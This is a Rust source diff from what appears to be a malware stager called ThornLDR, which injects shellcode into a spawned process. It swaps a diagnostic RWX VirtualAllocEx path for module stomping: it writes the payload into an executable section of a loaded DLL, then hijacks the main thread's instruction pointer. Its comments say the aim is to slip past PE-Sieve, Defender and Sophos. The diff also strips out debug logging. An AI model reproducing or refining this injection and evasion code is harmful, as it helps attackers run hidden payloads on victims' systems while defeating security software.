@@ -107,11 +107,6 @@ unsafe fn find_remote_stomp_target(
             let virt_addr = u32::from_le_bytes(hdr[sec+12..sec+16].try_into().ok()?) as usize;
             let chars     = u32::from_le_bytes(hdr[sec+36..sec+40].try_into().ok()?);
             if (chars & SCN_MEM_EXECUTE) != 0 && (chars & SCN_MEM_READ) != 0 && virt_size >= shellcode_len {
-                // Log which DLL was selected so we can see it in stager_dbg.txt
-                let dbg_msg = std::format!("stager stomp: {} (+0x{:X}), blob={}B\nfull path: {}\n",
-                    String::from_utf8_lossy(basename), virt_addr, shellcode_len,
-                    String::from_utf8_lossy(&name[..name_len]));
-                let _ = std::fs::write("C:\\Windows\\Temp\\stager_dbg.txt", dbg_msg.as_bytes());
                 return Some((base as usize + virt_addr) as *mut c_void);
             }
         }
@@ -196,8 +191,6 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
             .ok_or("resolve: K32GetModuleFileNameExA")?;
         let fn_write_mem       = dynload::write_process_memory()
             .ok_or("resolve: WriteProcessMemory")?;
-        let fn_create_thread    = dynload::create_remote_thread()
-            .ok_or("resolve: CreateRemoteThread")?;
         let fn_virtual_protect  = dynload::virtual_protect_ex()
             .ok_or("resolve: VirtualProtectEx")?;
         let fn_init_attr       = dynload::init_proc_thread_attr()
@@ -361,35 +354,53 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
             fn_t32first, fn_t32next, fn_open_thr, fn_suspend,
         );
 
-        // ── Step 6: DIAGNOSTIC — VirtualAllocEx instead of stomping ─────────
-        // Tests whether ThornLDR itself works correctly independent of the
-        // stomping mechanism. If thornldr_dbg.txt appears with this, CFG on
-        // the stomped DLL is the issue. REVERT to stomping after confirming.
-        let fn_valloc_ex = dynload::virtual_alloc_ex()
-            .ok_or("resolve: VirtualAllocEx")?;
-        const MEM_COMMIT_RESERVE: u32 = 0x3000;
-        const PAGE_EXECUTE_READWRITE: u32 = 0x40;
-        let stomp_addr = fn_valloc_ex(
-            pi.hProcess.0 as *mut c_void,
-            std::ptr::null_mut(),
-            shellcode.len(),
-            MEM_COMMIT_RESERVE,
-            PAGE_EXECUTE_READWRITE,
-        );
-        if stomp_addr.is_null() {
+        // ── Step 6: Find stomp target and write blob ──────────────────────────
+        // Writing into an existing MEM_IMAGE RX section makes the memory appear
+        // as a legitimate DLL mapping to scanners (PE-Sieve, Defender, etc.),
+        // unlike a private RWX VirtualAlloc which is an immediate red flag.
+        // Background threads in the target process are already suspended (step 5c),
+        // so no race exists between stomping and the thread executing.
+        let stomp_addr = match unsafe {
+            find_remote_stomp_target(
+                pi.hProcess.0 as *mut c_void,
+                shellcode.len(),
+                fn_enum_modules,
+                fn_get_filename,
+                fn_read_mem,
+            )
+        } {
+            Some(addr) => addr,
+            None => {
+                fn_delete_attr(attr_list);
+                let _ = fn_close_handle(parent_handle);
+                let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
+                let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
+                return Err("no suitable stomp target".into());
+            }
+        };
+
+        // Temporarily open the DLL section for writing, write the blob, restore RX.
+        let mut old_prot: u32 = 0;
+        if fn_virtual_protect(pi.hProcess.0 as *mut c_void, stomp_addr,
+                              shellcode.len(), PAGE_READWRITE, &mut old_prot) == 0 {
             fn_delete_attr(attr_list);
             let _ = fn_close_handle(parent_handle);
             let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
             let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
-            return Err("VirtualAllocEx failed".into());
+            return Err("VirtualProtectEx RW failed".into());
         }
-        if fn_write_mem(pi.hProcess.0 as *mut c_void, stomp_addr, shellcode.as_ptr() as *const c_void, shellcode.len(), std::ptr::null_mut()) == 0 {
+        if fn_write_mem(pi.hProcess.0 as *mut c_void, stomp_addr,
+                        shellcode.as_ptr() as *const c_void,
+                        shellcode.len(), std::ptr::null_mut()) == 0 {
             fn_delete_attr(attr_list);
             let _ = fn_close_handle(parent_handle);
             let _ = fn_close_handle(pi.hProcess.0 as *mut c_void);
             let _ = fn_close_handle(pi.hThread.0 as *mut c_void);
             return Err("WriteProcessMemory failed".into());
         }
+        // Restore execute permission — thread will run from here.
+        fn_virtual_protect(pi.hProcess.0 as *mut c_void, stomp_addr,
+                           shellcode.len(), PAGE_EXECUTE_READ, &mut old_prot);
 
         // ── Step 9: Hijack main thread RIP instead of CreateRemoteThread ────────
         // Sophos terminates threads created via CreateRemoteThread into non-image
@@ -422,28 +433,16 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
         let flags_ptr = ctx.add(FLAGS_OFFSET) as *mut u32;
         *flags_ptr = CONTEXT_FULL;
 
-        let gtc_ok = fn_get_ctx(pi.hThread.0 as *mut c_void, ctx);
-
-        let existing = std::fs::read_to_string("C:\\Windows\\Temp\\stager_dbg.txt").unwrap_or_default();
-        if gtc_ok == 0 {
-            let msg = std::format!("{}GetThreadContext failed\n", existing);
-            let _ = std::fs::write("C:\\Windows\\Temp\\stager_dbg.txt", msg.as_bytes());
-        } else {
+        if fn_get_ctx(pi.hThread.0 as *mut c_void, ctx) != 0 {
             // Redirect RIP to our shellcode
             let rip_ptr = ctx.add(RIP_OFFSET) as *mut u64;
             *rip_ptr = stomp_addr as u64;
             *flags_ptr = CONTEXT_FULL;
-
-            let stc_ok = fn_set_ctx(pi.hThread.0 as *mut c_void, ctx);
-            let msg = std::format!("{}SetThreadContext: {} RIP→0x{:X}\n",
-                existing, if stc_ok != 0 { "ok" } else { "FAILED" }, stomp_addr as u64);
-            let _ = std::fs::write("C:\\Windows\\Temp\\stager_dbg.txt", msg.as_bytes());
+            fn_set_ctx(pi.hThread.0 as *mut c_void, ctx);
         }
 
         // Resume the main thread — it now runs our shellcode.
         fn_resume(pi.hThread.0 as *mut c_void);
-
-        fn_sleep(2000);
 
         // Resume the background threads we suspended before stomping.
         if let Some(fn_res) = dynload::resume_thread() {
